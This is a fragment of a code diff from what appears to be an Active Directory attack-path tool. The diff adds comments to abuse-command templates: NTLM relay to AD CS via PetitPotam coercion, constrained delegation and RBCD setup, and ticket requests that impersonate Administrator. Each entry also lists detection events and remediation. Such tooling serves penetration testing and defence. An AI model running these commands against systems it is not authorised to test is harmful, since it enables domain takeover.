       `certipy relay -target rpc://<ca_host> -ca '<CA name>' -template <Machine|DomainController>
 PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(tgtName).toLowerCase()}`,
-    windowsAbuse: () => `certutil -config "<CA>" -getreg CA\\InterfaceFlags`,
+    windowsAbuse: () =>
+      `# Check CA InterfaceFlags for IF_ENFORCEENCRYPTICERTREQUEST\n` +
+      `certutil -config "<CA>" -getreg CA\\InterfaceFlags`,
     opsec: "Certificate issued to the target's machine account (Event ID 4886/4887) after RPC coercion traffic.",
     remediation: "Enable IF_ENFORCEENCRYPTICERTREQUEST on the CA and restart CertSvc.",
     references: ["BloodHound CE Edge: CoerceAndRelayNTLMToADCSRPC", "Certipy ESC11"]
@@ -1372,6 +1505,7 @@ PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(tgtName).toLow
       `# Check which attribute the ACE covers (see the evidence), then for example:\n` +
       `bloodyAD -d ${dom} -u '${srcSam}' -p '<pass>' --host ${dc} get writable --detail | grep -i '${stripDomain(tgtName)}'`,
     windowsAbuse: ({ tgtName }) =>
+      `# Inspect WriteProperty ACEs on the target\n` +
       `Get-DomainObjectAcl -Identity '${stripDomain(tgtName)}' -ResolveGUIDs | ? { $_.ActiveDirectoryRights -match 'WriteProperty' }`,
     opsec: "Attribute changes log Event ID 5136 on the target object.",
     remediation: "Remove the WriteProperty ACE, or scope it to an attribute that grants no control.",
@@ -1383,9 +1517,11 @@ PetitPotam.py -u '<user>' -p '<pass>' <attacker_ip> ${stripDomain(tgtName).toLow
     mitre: "T1134 (S4U2Self / Constrained Delegation via Computer Control)",
     summary: "Full control over a non-DC computer object allows configuring msDS-AllowedToDelegateTo and TRUSTED_TO_AUTH_FOR_DELEGATION (or RBCD), impersonating Administrator against DC SPNs.",
     linuxAbuse: ({ srcSam, dom, dc }) =>
+      `# Configure Constrained Delegation on the computer and request an S4U ticket\n` +
       `bloodyAD --host ${dc} -d ${dom} -u '${srcSam}' -p '<pass>' set object '${srcSam}' msDS-AllowedToDelegateTo -v 'ldap/${dc}'\n` +
       `impacket-getST -spn 'ldap/${dc}' -impersonate Administrator '${dom}/${srcSam}'`,
     windowsAbuse: ({ srcSam, dc }) =>
+      `# Configure Constrained Delegation or RBCD on the computer\n` +
       `Set-ADComputer '${srcSam}' -Add @{'msDS-AllowedToDelegateTo'='ldap/${dc}'} # or RBCD: Set-ADComputer '${srcSam}' -PrincipalsAllowedToDelegateToAccount (Get-ADComputer '<evilpc>')`,
     opsec: "Modifies computer UAC/delegation attributes (Event ID 4742 / 5136) followed by S4U2Self/S4U2Proxy TGS requests (Event ID 4769).",
     remediation: "Revoke WriteDacl/WriteOwner/GenericAll/GenericWrite on computer objects from non-Tier-0 principals.",
